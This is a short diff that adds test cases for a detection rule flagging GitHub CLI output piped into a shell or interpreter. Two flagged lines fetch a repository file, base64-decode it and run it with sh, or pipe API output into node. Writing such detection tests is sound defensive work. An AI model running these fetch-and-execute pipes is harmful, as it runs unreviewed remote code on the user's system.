@@ -1,0 +1,11 @@
+# ruleid: forkchop.gh-api-pipe-shell
+gh api repos/owner/repo/contents/script.sh --jq .content | base64 -d | sh
+
+# ruleid: forkchop.gh-api-pipe-shell
+gh api /user | node
+
+# ok: forkchop.gh-api-pipe-shell
+gh api /user | jq .login
+
+# ok: forkchop.gh-api-pipe-shell
+DATA=$(gh api /user)
